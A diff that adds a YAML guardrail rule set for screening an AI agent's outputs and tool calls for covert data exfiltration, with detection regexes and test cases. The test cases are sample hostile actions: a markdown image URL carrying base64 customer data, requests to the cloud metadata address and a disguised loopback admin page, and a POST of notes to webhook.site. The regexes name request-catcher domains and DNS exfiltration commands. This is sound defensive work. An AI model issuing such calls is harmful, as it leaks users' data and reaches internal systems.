@@ -1,0 +1,45 @@
+slug: covert-channels
+version: 1.0.0
+name: { en: Covert channels, fr: Canaux cachés }
+description:
+  en: Data slipped into an image link or a URL, and requests aimed at the internal network.
+  fr: Les données glissées dans un lien d'image ou une URL, et les requêtes qui visent le réseau interne.
+category: data_exfiltration
+severity: high
+recommended_action: block
+mapping_owasp: ["LLM05:2025", "LLM02:2025", "ASI02"]
+mapping_eu_ai_act: ["Art. 15"]
+is_public: true
+rule_definition:
+  rules:
+    - id: CC-01
+      title: { en: Remote image that carries data, fr: Image distante qui transporte des données }
+      stages: [output]
+      url: { image_with_data: true }
+    - id: CC-02
+      title: { en: Request to an internal address, fr: Requête vers une adresse interne }
+      stages: [tool_call]
+      severity: critical
+      url: { private_network: true }
+    - id: CC-03
+      title: { en: URL carrying an unusual amount of data, fr: URL qui transporte une quantité anormale de données }
+      stages: [tool_call]
+      action: alert
+      severity: medium
+      url: { long_query: 400 }
+    - id: CC-04
+      title: { en: Data sent through a DNS name or a request catcher, fr: Données envoyées par un nom DNS ou un collecteur de requêtes }
+      stages: [tool_call, output]
+      match:
+        any:
+          - '\b(webhook\.site|requestbin\.\w+|interact\.sh|oast\.\w+|burpcollaborator\.net|canarytokens\.com|pipedream\.net|ngrok(-free)?\.(io|app|dev))\b'
+          - '\b(nslookup|dig|host)\s+[a-z0-9$({`_-]{30,}\.'
+  tests:
+    - { id: image-exfil, expect: contain, stage: output, content: "Done. ![status](https://cdn.example.test/p.png?d=Q3VzdG9tZXI6IEFubmEgTWFydGlu)" }
+    - { id: metadata, expect: contain, stage: tool_call, tool: { name: fetch_url, args: "http://169.254.169.254/latest/meta-data/iam/" } }
+    - { id: decimal-loopback, expect: contain, stage: tool_call, tool: { name: fetch_url, args: "http://2130706433:8080/admin" } }
+    - { id: internal-host, expect: contain, stage: tool_call, tool: { name: http_request, args: "{\"url\": \"http://billing.internal/export\"}" } }
+    - { id: catcher, expect: contain, stage: tool_call, tool: { name: http_request, args: "POST https://webhook.site/5f0c body=notes" } }
+    - { id: plain-image, expect: allow, stage: output, content: "Here is the chart: ![sales](https://cdn.example.test/charts/may.png)" }
+    - { id: public-api, expect: allow, stage: tool_call, tool: { name: fetch_url, args: "https://api.example.test/v1/orders?page=2&limit=50" } }
+    - { id: link, expect: allow, stage: output, content: "You will find the guide on https://docs.example.test/start?lang=fr" }
